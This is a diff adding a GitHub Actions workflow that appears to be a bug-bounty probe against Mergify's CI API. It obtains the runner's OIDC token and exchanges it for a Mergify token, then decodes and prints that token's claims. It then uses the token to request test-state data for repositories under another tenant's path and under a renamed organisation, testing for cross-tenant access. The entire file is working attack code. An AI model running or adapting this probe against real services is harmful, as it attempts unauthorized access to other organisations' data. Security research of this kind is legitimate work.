@@ -1,0 +1,27 @@
+name: oidc same-name probe
+on: workflow_dispatch
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: exchange and probe
+        run: |
+          set +e
+          T=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=https%3A%2F%2Fapi.mergify.com")
+          ID=$(echo "$T" | jq -r .value)
+          EX=$(curl -sS -X POST https://api.mergify.com/v1/ci/oidc/exchange -H 'Content-Type: application/json' -d "{\"id_token\":\"$ID\"}")
+          MT=$(echo "$EX" | jq -r .token)
+          echo "TOKEN_LEN=${#MT}"
+          echo "CLAIMS=$(echo "$MT" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | head -c 500)"
+          req(){ code=$(curl -sS -o resp -w '%{http_code}' "$@"); echo "CODE=$code BODY=$(head -c 300 resp)"; }
+          for path in \
+            "BedheadProgrammer/repositories/mergify-bounty-sandbox-42a9" \
+            "mq-mergify-probe-moved-20261101/repositories/mergify-bounty-sandbox-42a9" \
+            "BedheadProgrammer/repositories/tenant-b-sandbox" \
+            "mq-mergify-probe-moved-20261101/repositories/tenant-b-sandbox" ; do
+            echo "--- $path"
+            req -H "Authorization: Bearer $MT" "https://api.mergify.com/v1/ci/$path/test-states"
+          done
